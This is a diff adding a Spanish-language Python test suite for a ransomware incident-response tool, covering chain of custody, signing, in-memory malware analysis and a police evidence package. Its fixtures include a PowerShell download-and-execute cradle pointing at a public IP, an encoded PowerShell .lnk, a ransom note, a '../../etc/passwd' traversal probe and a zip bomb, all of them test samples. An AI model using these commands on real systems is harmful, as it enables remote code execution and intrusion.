@@ -1,0 +1,272 @@
+#!/usr/bin/env python3
+# SPDX-License-Identifier: AGPL-3.0-or-later
+# Copyright (C) 2026 José Murillo Rajo · OCTOPUS Zero-Touch (ver LICENSE y NOTICE)
+"""Pruebas de la Sala de Análisis, cadena de custodia, análisis anti-bomba, broker y paquete policial."""
+import hashlib
+import io
+import json
+import os
+import sqlite3
+import sys
+import tempfile
+import zipfile
+from pathlib import Path
+
+RAIZ = Path(__file__).resolve().parents[2]
+sys.path.insert(0, str(RAIZ / "lib"))
+sys.path.insert(0, str(RAIZ / "agentes"))
+sys.path.insert(0, str(RAIZ / "herramientas"))
+
+import analisis_basico as ab
+import custodia
+import zerotouch_agent as za
+import paquete_policia as pp
+import pyzipper
+
+try:
+    sys.stdout.reconfigure(encoding="utf-8", errors="replace")
+except (AttributeError, ValueError):
+    pass
+FALLOS = []
+
+
+def chk(cond: bool, nombre: str, extra=""):
+    print(("PASS " if cond else "FAIL ") + nombre, "" if cond else extra)
+    if not cond:
+        FALLOS.append(nombre)
+
+
+tmp = Path(tempfile.mkdtemp(prefix="oct_sala_"))
+db = str(tmp / "test.db")
+custodia.DATA_DIR = tmp / "data"
+with sqlite3.connect(db) as c:
+    c.execute("CREATE TABLE incidents (id INTEGER PRIMARY KEY, hostname TEXT)")
+    c.execute("INSERT INTO incidents (id, hostname) VALUES (1, 'PC-ANA')")
+custodia.init(db)
+
+# 1. Cadena de custodia encadenada y detección de manipulación
+custodia.registrar(db, 1, "sistema", "DETECCION", "", "señuelo tocado")
+custodia.registrar(db, 1, "sistema", "COPIA_FORENSE", "snap123", "ok")
+custodia.registrar(db, 1, "admin@192.168.1.5", "ANALISIS", "a" * 64, "rapido")
+ok, msg = custodia.verificar_cadena(db, 1)
+chk(ok and len(custodia.listar(db, 1)) == 3, "cadena de custodia íntegra", msg)
+# Desde el programa no se puede cambiar ni borrar un eslabón
+for sql in ("UPDATE custodia_incidentes SET detalle = 'editado' WHERE seq = 2", "DELETE FROM custodia_incidentes"):
+    try:
+        with sqlite3.connect(db) as c:
+            c.execute(sql)
+        chk(False, "la base de datos impide tocar la cadena: " + sql.split()[0])
+    except sqlite3.DatabaseError:
+        chk(True, "la base de datos impide tocar la cadena: " + sql.split()[0])
+# Y si alguien lo hace a mano (quitando la protección), la verificación lo descubre
+with sqlite3.connect(db) as c:
+    c.execute("DROP TRIGGER custodia_sin_cambios")
+    c.execute("UPDATE custodia_incidentes SET detalle = 'editado' WHERE incidente_id = 1 AND seq = 2")
+ok2, msg2 = custodia.verificar_cadena(db, 1)
+chk(not ok2 and "#2" in msg2, "detecta manipulación en SQLite", msg2)
+
+# 2. Firma Ed25519 + constructor RFC 3161 DER
+datos = b"manifiesto de prueba\n"
+firma = custodia.firmar_bytes(datos, tmp / "data")
+chk(custodia.verificar_firma_bytes(datos, firma), "firma Ed25519 válida")
+chk(not custodia.verificar_firma_bytes(datos + b"x", firma), "firma Ed25519 rechaza alteración")
+tsq, nonce = custodia.construir_tsq_sha256(hashlib.sha256(datos).digest())
+chk(tsq[0] == 0x30 and hashlib.sha256(datos).digest() in tsq and nonce > 0, "solicitud RFC 3161 DER válida")
+
+# 3. Análisis estático: doble extensión, .lnk, PDF con /JS, IOCs y bomba ZIP sin extraer a disco
+res_nota = ab.analizar_bytes(
+    b"Your files have been encrypted. Pay 0.5 BTC to bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4 via http://abcdefghijklmnop.onion/pay",
+    "LEEME_RESCATE.txt",
+)
+chk(res_nota["sospechoso"] and res_nota["iocs"]["onions"] and res_nota["iocs"]["carteras"],
+    "detecta nota de rescate, .onion y cartera BTC", res_nota)
+
+res_pdf = ab.analizar_bytes(b"%PDF-1.7\n1 0 obj << /OpenAction 2 0 R /JS (app.alert(1)) >> endobj", "factura.pdf")
+chk(res_pdf["sospechoso"] and len(res_pdf["pdf"]) >= 2, "detecta PDF con /OpenAction y /JS", res_pdf)
+
+lnk_fake = b"\x4c\x00\x00\x00\x01\x14\x02\x00" + "powershell -enc SQBFAFgA http://185.220.101.7/a.ps1".encode("utf-16le")
+res_lnk = ab.analizar_bytes(lnk_fake, "Factura.pdf.lnk")
+chk(res_lnk["sospechoso"] and "powershell" in res_lnk["lnk"].lower() and "185.220.101.7" in res_lnk["iocs"]["ips"],
+    "detecta .lnk phishing con PowerShell e IP pública", res_lnk)
+
+# Bomba ZIP (2 MB de ceros comprimidos a ~2 KB -> ratio > 100:1)
+zb = io.BytesIO()
+with zipfile.ZipFile(zb, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+    zf.writestr("bomba.txt", b"\x00" * (2 * 1024 * 1024))
+res_zip = ab.analizar_bytes(zb.getvalue(), "adjunto.zip")
+chk(res_zip["comprimido"]["bomba_descompresion"] is True and res_zip["sospechoso"],
+    "frena bomba de descompresión sin extraer a disco", res_zip["comprimido"])
+
+# 4. El análisis en un proceso aparte (como en el Windows del servidor) da lo mismo y nunca escribe la muestra
+import sandbox_cliente as sbx
+antes = set(os.listdir(tempfile.gettempdir()))
+res_sub = sbx.analizar_en_memoria(lnk_fake, "Factura.pdf.lnk")
+chk(res_sub.get("aislamiento") == "proceso_en_memoria" and res_sub["sha256"] == res_lnk["sha256"],
+    "análisis en proceso aparte, en memoria", res_sub.get("aislamiento"))
+nuevos = [n for n in set(os.listdir(tempfile.gettempdir())) - antes if "Factura" in n]
+chk(not nuevos, "la muestra no se escribe en el disco", nuevos)
+
+# 5. Manifiesto de adquisición en el equipo
+carp_ev = tmp / "equipo"
+carp_ev.mkdir()
+(carp_ev / "malo.ps1").write_text("Invoke-WebRequest http://185.220.101.9/x", encoding="utf-8")
+adq = za._f_recoger(tmp / "evid", "PC-ANA", "1", [str(carp_ev)], [str(carp_ev / "malo.ps1")])
+man_adq = json.loads((tmp / "evid" / "MANIFIESTO_ADQUISICION.json").read_text(encoding="utf-8"))
+h_malo = hashlib.sha256((carp_ev / "malo.ps1").read_bytes()).hexdigest()
+chk(adq["total_archivos"] >= 1 and any(a["sha256"] == h_malo for a in man_adq["archivos_adquiridos"])
+    and man_adq["adquisicion_inicio_utc"].endswith("Z") and man_adq["volatiles"],
+    "manifiesto SHA-256 calculado en el equipo (hora UTC y datos del momento)", adq)
+chk(hashlib.sha256((tmp / "evid" / "MANIFIESTO_ADQUISICION.json").read_bytes()).hexdigest() == adq["sha256_manifiesto"],
+    "la huella del manifiesto cuadra")
+
+# 5b. «Conservar para denuncia» impide destruir las pruebas
+import incidentes
+db2 = str(tmp / "panel.db")
+incidentes.init(db2)
+with sqlite3.connect(db2) as c:
+    c.execute("INSERT INTO incidents (id, hostname, snapshot_forense, retencion_legal) VALUES (9, 'PC-ANA', 'abcd', 1)")
+ok_d, msg_d = incidentes.destruir_forense(9)
+chk(not ok_d and "denuncia" in msg_d, "con «Conservar para denuncia» no se pueden destruir las pruebas", msg_d)
+incidentes._paso(9, "Prueba de paso", True, "detalle")
+chk(any(e["accion"] == "OK: Prueba de paso" for e in custodia.listar(db2, 9)), "cada paso queda en la cadena de custodia")
+
+# 6. Paquete policial en dos capas (con lectura simulada desde cuarentena, sin restic ni Internet)
+custodia.registrar(db, 2, "sistema", "DETECCION", "", "ransomware")
+muestras_fake = {
+    "/C/Users/ana/malo.ps1": b"Invoke-Expression (New-Object Net.WebClient).DownloadString('http://185.220.101.9/p')",
+    "/evid/01_procesos_cmdline.txt": b"powershell.exe -enc AAA",
+}
+_leer_de_verdad = pp.sbx.leer_de_cuarentena
+pp.sbx.leer_de_cuarentena = lambda _b, _e, _s, ruta, limite=50_000_000: muestras_fake[ruta]
+custodia.TSA_URL_DEFECTO = ""  # sin Internet en la prueba
+ruta_zip, clave, res_p = pp.generar_paquete_policia(
+    db, {"id": 2, "hostname": "PC-ANA", "detectado": "2026-12-29T12:00:00Z", "origen": "agente",
+         "motivo": "señuelo modificado", "snapshot_forense": "abcd1234", "snapshot_restaurado": "11112222"},
+    [res_nota], "restic", {}, ["/C/Users/ana/malo.ps1"], ["/evid/01_procesos_cmdline.txt"],
+    (tmp / "evid" / "MANIFIESTO_ADQUISICION.json").read_bytes(), "admin@192.168.1.5", tmp / "out",
+)
+with zipfile.ZipFile(ruta_zip, "r") as zout:
+    nombres = set(zout.namelist())
+    chk("00_LEEME_POLICIA_Y_DENUNCIA.txt" in nombres and "01_ACTA_CADENA_CUSTODIA.txt" in nombres
+        and "06_MANIFIESTO_SHA256.sha256" in nombres and "07_FIRMA_SERVIDOR.sig" in nombres
+        and "10_MUESTRAS_CIFRADAS.zip" in nombres, "paquete policial contiene todas las capas", nombres)
+    chk(clave.encode() not in zout.read("00_LEEME_POLICIA_Y_DENUNCIA.txt"), "la contraseña NO va dentro del ZIP")
+    # Verificar 06_MANIFIESTO_SHA256.sha256 archivo por archivo (equivalente a sha256sum -c)
+    man = zout.read("06_MANIFIESTO_SHA256.sha256").decode("utf-8")
+    ok_sha = all(hashlib.sha256(zout.read(nom)).hexdigest() == h
+                 for h, nom in (l.split("  ", 1) for l in man.splitlines() if l.strip()))
+    chk(ok_sha, "06_MANIFIESTO_SHA256.sha256 verifica todos los archivos del paquete")
+    chk(custodia.verificar_firma_bytes(zout.read("06_MANIFIESTO_SHA256.sha256"),
+                                       json.loads(zout.read("07_FIRMA_SERVIDOR.sig"))),
+        "firma Ed25519 del paquete policial válida")
+    # Verificar que 10_MUESTRAS_CIFRADAS.zip está cifrado AES-256 y se abre con la contraseña
+    with pyzipper.AESZipFile(io.BytesIO(zout.read("10_MUESTRAS_CIFRADAS.zip")), "r") as zc:
+        try:
+            zc.read("C/Users/ana/malo.ps1")
+            chk(False, "las muestras sin contraseña no se pueden leer")
+        except RuntimeError:
+            chk(True, "las muestras sin contraseña no se pueden leer")
+        zc.setpassword(clave.encode("utf-8"))
+        chk(zc.read("C/Users/ana/malo.ps1") == muestras_fake["/C/Users/ana/malo.ps1"],
+            "con la contraseña las muestras salen idénticas byte a byte")
+
+pp.sbx.leer_de_cuarentena = _leer_de_verdad
+custodia.TSA_URL_DEFECTO = ""
+
+# 7. De verdad, con restic: la sala examina en memoria y el paquete sale entero (si restic está instalado)
+import shutil as _sh
+import mantenimiento as _m
+restic = _m.restic_bin()
+if os.path.isfile(restic) or _sh.which("restic"):
+    boveda = tmp / "boveda"
+    repo = boveda / "octopus-cuarentena"
+    os.environ.update(OCTOPUS_BOVEDA_DIR=str(boveda), RESTIC_PASSWORD_CUARENTENA="clave-de-prueba",
+                      RESTIC_REPOSITORY_CUARENTENA="rest:https://127.0.0.1:1/octopus-cuarentena")
+    os.environ["OCTOPUS_DATA"] = str(tmp / "data")
+    renv = dict(os.environ, RESTIC_REPOSITORY=str(repo), RESTIC_PASSWORD="clave-de-prueba",
+                RESTIC_CACHE_DIR=str(tmp / "cache"))
+    import subprocess as _sp
+    _sp.run([restic, "init"], env=renv, capture_output=True, timeout=120)
+    equipo = tmp / "pc_atacado"
+    (equipo / "Documentos").mkdir(parents=True)
+    (equipo / "Documentos" / "LEEME_RESCATE.txt").write_bytes(
+        b"Pay 1 BTC to bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4 http://abcdefghijklmnop.onion/pay")
+    (equipo / "Documentos" / "Factura.pdf.lnk").write_bytes(lnk_fake)
+    (equipo / "Documentos" / "foto.jpg").write_bytes(b"\xff\xd8\xff" + b"x" * 1000)
+    r = _sp.run([restic, "backup", str(equipo), "--json", "--tag", "forense"], env=renv, capture_output=True,
+                text=True, encoding="utf-8", errors="replace", timeout=300)
+    snap = [json.loads(l) for l in r.stdout.splitlines() if '"summary"' in l][0]["snapshot_id"]
+    incidentes.SANDBOX_ROOT = str(tmp / "sala")
+    with sqlite3.connect(db2) as c:
+        c.execute("INSERT INTO incidents (id, hostname, snapshot_forense, detectado, motivo, origen, evidencias) VALUES "
+                  "(20, 'PC-ANA', ?, ?, 'señuelo cambiado', 'agente', ?)",
+                  (snap, "2026-12-29T12:00:00+00:00",
+                   json.dumps([str(equipo / "Documentos" / "LEEME_RESCATE.txt")])))
+    antes = {p.name for p in Path(tempfile.gettempdir()).iterdir()}
+    ok_s, msg_s = incidentes.preparar_sala(20)
+    idx = incidentes.indice(20)
+    nombres = {a["ruta"].rsplit("/", 1)[-1]: a for a in idx}
+    chk(ok_s and "LEEME_RESCATE.txt" in nombres and nombres["LEEME_RESCATE.txt"]["sospechoso"]
+        and "señalado por el detector" in nombres["LEEME_RESCATE.txt"]["motivos"], "la sala se prepara con restic", msg_s)
+    chk(not any(p.is_file() and p.name not in ("indice.json", "sala.json") for p in (tmp / "sala" / "20").iterdir()),
+        "en la sala solo queda el índice (ninguna muestra en el disco)", list((tmp / "sala" / "20").iterdir()))
+    chk(not [n for n in {p.name for p in Path(tempfile.gettempdir()).iterdir()} - antes if "Factura" in n or "LEEME" in n],
+        "nada de la muestra en la carpeta temporal")
+    lnk_ruta = nombres["Factura.pdf.lnk"]["ruta"]
+    det = incidentes.ver_archivo(20, lnk_ruta)
+    chk("powershell" in det["lnk"].lower() and det["sha256"] == hashlib.sha256(lnk_fake).hexdigest(),
+        "examinar un archivo de la sala (en memoria)", det.get("lnk"))
+    try:
+        incidentes.ver_archivo(20, "../../etc/passwd")
+        chk(False, "no deja leer algo que no está en la sala")
+    except ValueError:
+        chk(True, "no deja leer algo que no está en la sala")
+    zip_p, clave_p = incidentes.paquete_policia(20, actor="prueba")
+    chk(bool(zip_p) and os.path.isfile(zip_p), "paquete para la policía desde la sala real", clave_p)
+    if zip_p:
+        with zipfile.ZipFile(zip_p) as z:
+            with pyzipper.AESZipFile(io.BytesIO(z.read("10_MUESTRAS_CIFRADAS.zip"))) as zc:
+                zc.setpassword(clave_p.encode())
+                dentro = [n for n in zc.namelist() if n.endswith("Factura.pdf.lnk")]
+                chk(dentro and zc.read(dentro[0]) == lnk_fake, "las muestras van cifradas e idénticas", zc.namelist())
+            iocs_txt = z.read("03_IOCS_Y_INDICADORES.txt").decode("utf-8")
+            chk("bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4" in iocs_txt and "185.220.101.7" in iocs_txt,
+                "las pistas (cartera, IP) van en el paquete", iocs_txt[:400])
+    ok_c, txt_c = custodia.verificar_cadena(db2, 20)
+    chk(ok_c and any(e["accion"] == "PAQUETE_POLICIA_LISTO" for e in custodia.listar(db2, 20)),
+        "todo queda en la cadena de custodia", txt_c)
+    incidentes._preparar_y_apuntar(9)          # copia forense que no existe
+    chk(incidentes.error_sala(9) and not incidentes.sala_preparada(9), "si la sala falla, queda el aviso OCT-SALA-01",
+        incidentes.error_sala(9))
+    import avisos as _av
+    chk(_av.ficha("OCT-SALA-01", detalle="x")["titulo"] and _av.ficha("OCT-SALA-02", detalle="x")["titulo"],
+        "los avisos nuevos están en el catálogo")
+else:
+    print("(sin restic: se salta la prueba con una copia de verdad)")
+
+# 8. Las páginas del panel (incidente y sala) se ven bien con lo nuevo
+os.environ.update(DB_PATH=str(tmp / "web.db"), ADMIN_PASSWORD="ClaveInicialDePrueba-123", PANEL_HTTPS="0")
+import admin_panel as ap
+from flask import render_template, session as _ses
+inc_web = {"id": 5, "hostname": "PC-ANA", "estado": "contenido", "motivo": "señuelo", "detectado": "2026-12-29T12:00:00Z",
+           "origen": "agente", "aislado": 1, "pasos": [], "evidencias": ["C:\\x.exe"], "snapshot_forense": "abcd",
+           "retencion_legal": 1, "clave_paquete": None}
+with ap.app.test_request_context("/incidentes/5"):
+    _ses["role"] = "admin"
+    h = render_template("incidente.html", inc=inc_web, sala=True, preparando=None,
+                        resumen_sala={"examinados": 3, "total_en_copia": 9}, cadena_ok=True, cadena_txt="ok",
+                        paquete={"clave": "CLAVE-XYZ", "listo": True}, archivos=[])
+    chk("Preparar paquete para la policía" in h and "CLAVE-XYZ" in h and "Conservando para denuncia" in h
+        and "Destruir copia forense" not in h, "página del incidente: paquete, contraseña y pruebas protegidas")
+    det = {"ruta": "C/x.lnk", "tipo": "Acceso directo", "sha256": "a" * 64, "entropia": 3.1, "nivel_riesgo": "alto",
+           "motivos": ["doble extensión"], "lnk": "powershell -enc", "pe": None, "hex": "00", "strings": "", "yara": "",
+           "iocs": {"ips": ["185.220.101.7"], "carteras": ["bc1q..."]}}
+    h2 = render_template("sala.html", inc=inc_web, archivos=[dict(det, sospechoso=True, tamano=10)], detalle=det,
+                         error=None, resumen_sala={"examinados": 1, "total_en_copia": 2})
+    chk("Pistas del atacante" in h2 and "185.220.101.7" in h2 and "Terminal" not in h2,
+        "página de la sala: pistas para la denuncia y sin terminal")
+chk("/incidentes/<int:inc_id>/sala/ejecutar" not in {r.rule for r in ap.app.url_map.iter_rules()},
+    "ya no se pueden ejecutar comandos en la sala")
+
+print("FALLOS:", FALLOS or "ninguno")
+sys.exit(1 if FALLOS else 0)
